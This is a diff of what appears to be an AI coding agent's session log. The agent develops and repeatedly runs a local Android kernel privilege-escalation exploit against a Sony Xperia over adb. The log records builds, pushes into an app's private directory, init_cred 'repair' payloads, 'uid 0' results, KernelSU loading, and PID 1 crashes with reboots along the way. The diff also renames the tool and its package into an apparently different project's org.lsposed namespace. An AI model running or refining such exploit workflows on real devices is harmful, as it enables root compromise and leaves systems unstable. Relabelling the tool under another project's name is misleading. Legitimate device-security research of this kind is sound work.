-> - Ran ``{ diff -u src/core/common.h /tmp/ghostlock-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/ghostlock-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/ghostlock-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/ghostlock-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v17-prebuilt-initcred-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
+> - Ran ``{ diff -u src/core/common.h /tmp/lsprivilege-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/lsprivilege-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/lsprivilege-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/lsprivilege-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v17-prebuilt-initcred-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
 >
 > The V16 slide-only probe restored the historical consumer timing and compact
 > field placement, but Xperia's working primitive additionally needs the newer
@@ -4928,7 +4928,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > swaps directly to that pinned payload and fires `init_cred + 8` repair without
 > running another collision search, reducing PID 1's exposure to the route time.
 > EOF
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v17-prebuilt-initcred-repair repro/xperia-first-success/v17-prebuilt-initcred-repair.patch && git commit -m 'Prebuild Xperia init cred repair payload'; git status --short``
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v17-prebuilt-initcred-repair repro/xperia-first-success/v17-prebuilt-initcred-repair.patch && git commit -m 'Prebuild Xperia init cred repair payload'; git status --short``
 >
 > </details>
 >
@@ -4938,7 +4938,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v17-prebuilt-initcred-repair && chmod 700 files/ghostlock-v17-prebuilt-initcred-repair && rm -f files/.ghostlock_ksu.log"' < repro/xperia-first-success/ghostlock-v17-prebuilt-initcred-repair; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v17-prebuilt-initcred-repair 2>&1'" | tee runlogs/xperia_v17_prebuilt_initcred_repair_try1.log`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v17-prebuilt-initcred-repair && chmod 700 files/lsprivilege-v17-prebuilt-initcred-repair && rm -f files/.lsprivilege_ksu.log"' < repro/xperia-first-success/lsprivilege-v17-prebuilt-initcred-repair; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v17-prebuilt-initcred-repair 2>&1'" | tee runlogs/xperia_v17_prebuilt_initcred_repair_try1.log`
 >
 > </details>
 >
@@ -4948,9 +4948,9 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, ran 2 commands</summary>
 >
-> - Ran `rg -n "mcast ghost disarm|disarm|ETIMEDOUT|110|timeout|ROUTE_WAIT_SECONDS|usleep\(.*000" /tmp/ghostlock-main-src/src/core/{main.c,fops.c,util.c} | head -240; sed -n '180,370p' /tmp/ghostlock-main-src/src/core/main.c`
-> - Wrote `/tmp/ghostlock-main-src/src/core/main.c` (+12 -1)
-> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v18-fast-prebuilt-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v18-fast-prebuilt-repair && shasum -a 256 ghostlock`
+> - Ran `rg -n "mcast ghost disarm|disarm|ETIMEDOUT|110|timeout|ROUTE_WAIT_SECONDS|usleep\(.*000" /tmp/lsprivilege-main-src/src/core/{main.c,fops.c,util.c} | head -240; sed -n '180,370p' /tmp/lsprivilege-main-src/src/core/main.c`
+> - Wrote `/tmp/lsprivilege-main-src/src/core/main.c` (+12 -1)
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v18-fast-prebuilt-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v18-fast-prebuilt-repair && shasum -a 256 lsprivilege`
 >
 > </details>
 >
@@ -4958,7 +4958,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `{ diff -u src/core/common.h /tmp/ghostlock-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/ghostlock-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/ghostlock-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/ghostlock-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v18-fast-prebuilt-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
+> - Ran `{ diff -u src/core/common.h /tmp/lsprivilege-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/lsprivilege-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/lsprivilege-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/lsprivilege-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v18-fast-prebuilt-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
 >
 > V17 proved the prebuilt repair path: W2b completed and the victim reported
 > uid 0, but PID 1 still aborted after the roughly two-second waiter route.
@@ -4966,7 +4966,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 > normal W1/W2 timing remains unchanged; repair should land about 750 ms sooner,
 > while the owner-thread join may finish later without extending corruption.
 > EOF
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v18-fast-prebuilt-repair repro/xperia-first-success/v18-fast-prebuilt-repair.patch && git commit -m 'Shorten Xperia prebuilt repair window'; adb wait-for-device; for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)'`
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v18-fast-prebuilt-repair repro/xperia-first-success/v18-fast-prebuilt-repair.patch && git commit -m 'Shorten Xperia prebuilt repair window'; adb wait-for-device; for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)'`
 >
 > </details>
 >
@@ -4976,7 +4976,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb get-state; adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package; echo system_server=$(pidof system_server); run-as com.ghostlock.app sh -c "echo ---ksu---; cat files/.ghostlock_ksu.log 2>/dev/null"; echo ---crash-count---; logcat -b crash -d 2>/dev/null | wc -l; logcat -b crash -d -t 30 2>/dev/null'`
+> - Ran `adb get-state; adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package; echo system_server=$(pidof system_server); run-as org.lsposed.lsprivilege sh -c "echo ---ksu---; cat files/.lsprivilege_ksu.log 2>/dev/null"; echo ---crash-count---; logcat -b crash -d 2>/dev/null | wc -l; logcat -b crash -d -t 30 2>/dev/null'`
 >
 > </details>
 >
@@ -4994,16 +4994,16 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `sleep 5; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v18-fast-prebuilt-repair && chmod 700 files/ghostlock-v18-fast-prebuilt-repair && rm -f files/.ghostlock_ksu.log"' < repro/xperia-first-success/ghostlock-v18-fast-prebuilt-repair; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_fast_prebuilt_repair_try1.log`
+> - Ran `sleep 5; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v18-fast-prebuilt-repair && chmod 700 files/lsprivilege-v18-fast-prebuilt-repair && rm -f files/.lsprivilege_ksu.log"' < repro/xperia-first-success/lsprivilege-v18-fast-prebuilt-repair; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_fast_prebuilt_repair_try1.log`
 > - Ran `adb reboot && adb wait-for-device && for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime); pm path me.weishu.kernelsu; service check activity; service check package'`
 >
 > </details>
 >
-> 设备已恢复并解锁，开机 25 秒，KernelSU 包路径已确认。等待 5 秒后复制真实 `libksud.so` 到 GhostLock 私有目录并执行 V18。
+> 设备已恢复并解锁，开机 25 秒，KernelSU 包路径已确认。等待 5 秒后复制真实 `libksud.so` 到 LSPrivilege 私有目录并执行 V18。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `sleep 5; apk=$(adb shell pm path me.weishu.kernelsu | tr -d '\r' | sed 's/^package://'); base=${apk%/base.apk}; adb shell "ls -l '$base/lib/arm64/libksud.so'"; adb shell "cat '$base/lib/arm64/libksud.so'" | adb shell 'run-as com.ghostlock.app sh -c "cat > files/ksud.real && chmod 700 files/ksud.real && mv files/ksud.real files/ksud && rm -f files/.ghostlock_ksu.log"'; adb shell 'run-as com.ghostlock.app ls -l files/ksud; logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_real_kernelsu_try1.log`
+> - Ran `sleep 5; apk=$(adb shell pm path me.weishu.kernelsu | tr -d '\r' | sed 's/^package://'); base=${apk%/base.apk}; adb shell "ls -l '$base/lib/arm64/libksud.so'"; adb shell "cat '$base/lib/arm64/libksud.so'" | adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/ksud.real && chmod 700 files/ksud.real && mv files/ksud.real files/ksud && rm -f files/.lsprivilege_ksu.log"'; adb shell 'run-as org.lsposed.lsprivilege ls -l files/ksud; logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_real_kernelsu_try1.log`
 >
 > </details>
 >
@@ -5019,7 +5019,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `sleep 4; adb shell 'run-as com.ghostlock.app sh -c "rm -f files/.ghostlock_ksu.log"; logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_real_kernelsu_try2.log`
+> - Ran `sleep 4; adb shell 'run-as org.lsposed.lsprivilege sh -c "rm -f files/.lsprivilege_ksu.log"; logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_real_kernelsu_try2.log`
 >
 > </details>
 >
@@ -5027,38 +5027,38 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package; echo crash=$(logcat -b crash -d 2>/dev/null | wc -l)'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && rm -f .ghostlock_ksu.log && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_real_kernelsu_try3_sameboot.log`
+> - Ran `adb shell 'echo uptime=$(cat /proc/uptime) enforce=$(getenforce); service check activity; service check package; echo crash=$(logcat -b crash -d 2>/dev/null | wc -l)'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && rm -f .lsprivilege_ksu.log && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v18-fast-prebuilt-repair 2>&1'" | tee runlogs/xperia_v18_real_kernelsu_try3_sameboot.log`
 >
 > </details>
 >
 > 同一开机第三次命中：W2 第二轮成功、快速修复完成、子进程 uid 0。随后在 `exploit complete` 后立即断开。隔离版在相同位置稳定，因此差异只剩真实 root 脚本；很可能 `ksud` 已开始 late-load 并触发重启，只是日志尚未通过 adb 返回。
 >
-> 设备恢复后我会先读取持久化 `.ghostlock_ksu.log`，不立即再次执行。
+> 设备恢复后我会先读取持久化 `.lsprivilege_ksu.log`，不立即再次执行。
 >
 > 设备已连接但 CE 仍未解锁，所以应用私有日志暂时不可读；我继续等待解锁状态，不会触发攻击。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb wait-for-device && for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime); service check activity; service check package; echo ---ksulog---; run-as com.ghostlock.app cat files/.ghostlock_ksu.log 2>/dev/null; echo ---crash---; logcat -b crash -d -t 80 2>/dev/null'`
+> - Ran `adb wait-for-device && for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime); service check activity; service check package; echo ---ksulog---; run-as org.lsposed.lsprivilege cat files/.lsprivilege_ksu.log 2>/dev/null; echo ---crash---; logcat -b crash -d -t 80 2>/dev/null'`
 >
 > </details>
 >
-> `.ghostlock_ksu.log` 为空，证明真实 `ksud` 根本没有启动；重启仍是 PID 1 `init` abort。V18 的 250 ms 污染窗口只是在隔离测试中偶然存活，尚不够可靠。
+> `.lsprivilege_ksu.log` 为空，证明真实 `ksud` 根本没有启动；重启仍是 PID 1 `init` abort。V18 的 250 ms 污染窗口只是在隔离测试中偶然存活，尚不够可靠。
 >
 > 我把快速修复 waiter 超时从 250 ms 降到 100 ms（主线程在 50 ms 时触发，仍保留约 50 ms 竞争余量），先恢复假 `ksud` 做隔离验证，不继续加载真实 KernelSU。
 >
 > <details><summary>Edited a file, ran 2 commands</summary>
 >
-> - Wrote `/tmp/ghostlock-main-src/src/core/main.c` (+1 -1)
-> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v19-build.log && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v19-100ms-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v19-100ms-repair && shasum -a 256 ghostlock`
-> - Ran `{ diff -u src/core/common.h /tmp/ghostlock-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/ghostlock-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/ghostlock-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/ghostlock-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v19-100ms-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
+> - Wrote `/tmp/lsprivilege-main-src/src/core/main.c` (+1 -1)
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v19-build.log && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v19-100ms-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v19-100ms-repair && shasum -a 256 lsprivilege`
+> - Ran `{ diff -u src/core/common.h /tmp/lsprivilege-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/lsprivilege-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/lsprivilege-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/lsprivilege-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v19-100ms-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
 >
 > V18 survived one isolated run but later real-loader runs rebooted before the
 > root script, with an empty loader log and PID 1 abort evidence. KernelSU was
 > not involved. V19 reduces only the prebuilt repair wait from 250 ms to 100 ms;
 > the trigger still starts after 50 ms, leaving a 50 ms scheduling window.
 > EOF
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v19-100ms-repair repro/xperia-first-success/v19-100ms-repair.patch && git commit -m 'Reduce Xperia init cred repair to 100ms'; test -f /tmp/ghostlock-fake-ksud && cat /tmp/ghostlock-fake-ksud || true`
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v19-100ms-repair repro/xperia-first-success/v19-100ms-repair.patch && git commit -m 'Reduce Xperia init cred repair to 100ms'; test -f /tmp/lsprivilege-fake-ksud && cat /tmp/lsprivilege-fake-ksud || true`
 >
 > </details>
 >
@@ -5066,7 +5066,7 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v19-100ms-repair && chmod 700 files/ghostlock-v19-100ms-repair"' < repro/xperia-first-success/ghostlock-v19-100ms-repair; adb shell 'run-as com.ghostlock.app sh -c "cat > files/ksud && chmod 700 files/ksud && rm -f files/.ghostlock_ksu.log"' < /tmp/ghostlock-fake-ksud; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as com.ghostlock.app sh -c 'cd files && GHOSTLOCK_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD GHOSTLOCK_CORE=3 GHOSTLOCK_CONSUMER_CORE=4 ./ghostlock-v19-100ms-repair 2>&1'" | tee runlogs/xperia_v19_100ms_repair_isolated_try1.log`
+> - Ran `adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v19-100ms-repair && chmod 700 files/lsprivilege-v19-100ms-repair"' < repro/xperia-first-success/lsprivilege-v19-100ms-repair; adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/ksud && chmod 700 files/ksud && rm -f files/.lsprivilege_ksu.log"' < /tmp/lsprivilege-fake-ksud; adb shell 'logcat -b crash -c; echo uptime=$(cat /proc/uptime); service check activity; service check package'; set -o pipefail; adb shell "run-as org.lsposed.lsprivilege sh -c 'cd files && LSPRIVILEGE_HOME=\$PWD TMPDIR=\$PWD HOME=\$PWD LSPRIVILEGE_CORE=3 LSPRIVILEGE_CONSUMER_CORE=4 ./lsprivilege-v19-100ms-repair 2>&1'" | tee runlogs/xperia_v19_100ms_repair_isolated_try1.log`
 >
 > </details>
 >
@@ -5074,8 +5074,8 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Edited a file, ran a command</summary>
 >
-> - Wrote `/tmp/ghostlock-main-src/src/core/main.c` (+5 -3)
-> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v20-build.log && cp ghostlock /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v20-20ms-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/ghostlock-app/repro/xperia-first-success/ghostlock-v20-20ms-repair && shasum -a 256 ghostlock; rg -n "fast_repair_route.*5000|20000000|\? 5000" src/core/main.c`
+> - Wrote `/tmp/lsprivilege-main-src/src/core/main.c` (+5 -3)
+> - Ran `make clean && make NDK_ROOT=$HOME/Library/Android/sdk/ndk/30.0.16248370 >/tmp/v20-build.log && cp lsprivilege /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v20-20ms-repair && chmod 755 /Users/nickji/Documents/Program/Analysis/lsprivilege-app/repro/xperia-first-success/lsprivilege-v20-20ms-repair && shasum -a 256 lsprivilege; rg -n "fast_repair_route.*5000|20000000|\? 5000" src/core/main.c`
 >
 > </details>
 >
@@ -5083,14 +5083,14 @@ V8 已保存并提交为 `e5f7990`，改用无反写副作用的 leaf-zero W1。
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `{ diff -u src/core/common.h /tmp/ghostlock-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/ghostlock-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/ghostlock-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/ghostlock-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v20-20ms-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
+> - Ran `{ diff -u src/core/common.h /tmp/lsprivilege-main-src/src/core/common.h || true; diff -u src/core/util.c /tmp/lsprivilege-main-src/src/core/util.c || true; diff -u src/core/main.c /tmp/lsprivilege-main-src/src/core/main.c || true; } | sed 's#--- src/#--- a/src/#; s#+++ /tmp/lsprivilege-main-src/src/#+++ b/src/#' > repro/xperia-first-success/v20-20ms-repair.patch; cat >> repro/xperia-first-success/README.md <<'EOF'
 >
 > V19 still rebooted after a successful isolated uid-0 run, so 100 ms was not
 > short enough. V20 uses a 5 ms trigger delay and 20 ms waiter timeout only for
 > the prebuilt W2b route, leaving roughly 15 ms for the consumer race. Normal
 > W1 and W2 retain their established 50 ms / 1 s timing.
 > EOF
-> git add repro/xperia-first-success/README.md repro/xperia-first-success/ghostlock-v20-20ms-repair repro/xperia-first-success/v20-20ms-repair.patch && git commit -m 'Trigger Xperia init cred repair in 20ms'; adb wait-for-device; for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)'`
+> git add repro/xperia-first-success/README.md repro/xperia-first-success/lsprivilege-v20-20ms-repair repro/xperia-first-success/v20-20ms-repair.patch && git commit -m 'Trigger Xperia init cred repair in 20ms'; adb wait-for-device; for i in $(seq 1 120); do b=$(adb shell getprop sys.boot_completed 2>/dev/null | tr -d '\r'); c=$(adb shell getprop sys.user.0.ce_available 2>/dev/null | tr -d '\r'); [ "$b" = 1 ] && [ "$c" = true ] && break; sleep 2; done; adb shell 'echo boot=$(getprop sys.boot_completed) ce=$(getprop sys.user.0.ce_available) uptime=$(cat /proc/uptime)'`
 >
 > </details>
 </details>
@@ -5120,11 +5120,11 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > - Ran `set -e
 > adb get-state
-> adb shell 'getprop sys.boot_completed; test -d /data/user/0/com.ghostlock.app && echo ce-ready'
-> ls -l repro/xperia-first-success/ghostlock-v20-20ms-repair /tmp/ghostlock-fake-ksud
-> adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v20-20ms-repair && chmod 700 files/ghostlock-v20-20ms-repair"' < repro/xperia-first-success/ghostlock-v20-20ms-repair
-> adb shell 'run-as com.ghostlock.app sh -c "cat > files/ksud && chmod 700 files/ksud"' < /tmp/ghostlock-fake-ksud
-> adb shell 'run-as com.ghostlock.app ls -l files/ghostlock-v20-20ms-repair files/ksud'`
+> adb shell 'getprop sys.boot_completed; test -d /data/user/0/org.lsposed.lsprivilege && echo ce-ready'
+> ls -l repro/xperia-first-success/lsprivilege-v20-20ms-repair /tmp/lsprivilege-fake-ksud
+> adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v20-20ms-repair && chmod 700 files/lsprivilege-v20-20ms-repair"' < repro/xperia-first-success/lsprivilege-v20-20ms-repair
+> adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/ksud && chmod 700 files/ksud"' < /tmp/lsprivilege-fake-ksud
+> adb shell 'run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v20-20ms-repair files/ksud'`
 >
 > </details>
 >
@@ -5132,13 +5132,13 @@ V20 已部署前准备完成并提交为 `6214132`。手机 CE 仍未解锁；�
 >
 > <details><summary>Ran 2 commands</summary>
 >
-> - Ran `adb shell 'id; pm path com.ghostlock.app; run-as com.ghostlock.app id; run-as com.ghostlock.app pwd; run-as com.ghostlock.app ls -ld . files 2>&1' ; ls -l repro/xperia-first-success/ghostlock-v20-20ms-repair /tmp/ghostlock-fake-ksud`
+> - Ran `adb shell 'id; pm path org.lsposed.lsprivilege; run-as org.lsposed.lsprivilege id; run-as org.lsposed.lsprivilege pwd; run-as org.lsposed.lsprivilege ls -ld . files 2>&1' ; ls -l repro/xperia-first-success/lsprivilege-v20-20ms-repair /tmp/lsprivilege-fake-ksud`
 > - Ran `set -e
-> adb shell 'run-as com.ghostlock.app sh -c "cat > files/ghostlock-v20-20ms-repair && chmod 700 files/ghostlock-v20-20ms-repair"' < repro/xperia-first-success/ghostlock-v20-20ms-repair
-> adb shell 'run-as com.ghostlock.app sh -c "cat > files/ksud && chmod 700 files/ksud && rm -f files/.ghostlock_ksu.log files/.ghostlock_crash"' < /tmp/ghostlock-fake-ksud
-> adb shell 'run-as com.ghostlock.app ls -l files/ghostlock-v20-20ms-repair files/ksud'
+> adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/lsprivilege-v20-20ms-repair && chmod 700 files/lsprivilege-v20-20ms-repair"' < repro/xperia-first-success/lsprivilege-v20-20ms-repair
+> adb shell 'run-as org.lsposed.lsprivilege sh -c "cat > files/ksud && chmod 700 files/ksud && rm -f files/.lsprivilege_ksu.log files/.lsprivilege_crash"' < /tmp/lsprivilege-fake-ksud
+> adb shell 'run-as org.lsposed.lsprivilege ls -l files/lsprivilege-v20-20ms-repair files/ksud'
 > mkdir -p runlogs
